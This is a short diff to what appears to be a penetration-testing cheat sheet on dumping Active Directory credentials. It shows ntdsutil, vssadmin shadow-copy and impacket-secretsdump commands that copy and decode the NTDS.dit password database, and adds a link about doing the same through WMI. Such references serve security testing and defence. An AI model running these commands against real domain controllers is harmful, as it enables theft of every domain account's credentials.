@@ -174,7 +174,9 @@ ntdsutil.exe "ac i ntds" "ifm" "create full C:\temp" q q
 impacket-secretsdump -system SYSTEM -security SECURITY -ntds ntds.dit LOCAL
 ```
 
-### Volume Shadow Copy (`vssadmin` / `diskshadow` + `robocopy`)
+### Volume Shadow Copy (`vssadmin` / `diskshadow` + `robocopy` / `WMI`)
+
+See [WMI Attacks](wmi-attacks.md#4-win32_shadowcopy-ntdsdit--cor_profiler-registry-hijack) for `Win32_ShadowCopy` local and remote `NTDS.dit` extraction via PowerShell.
 
 ```cmd
 vssadmin create shadow /for=C:
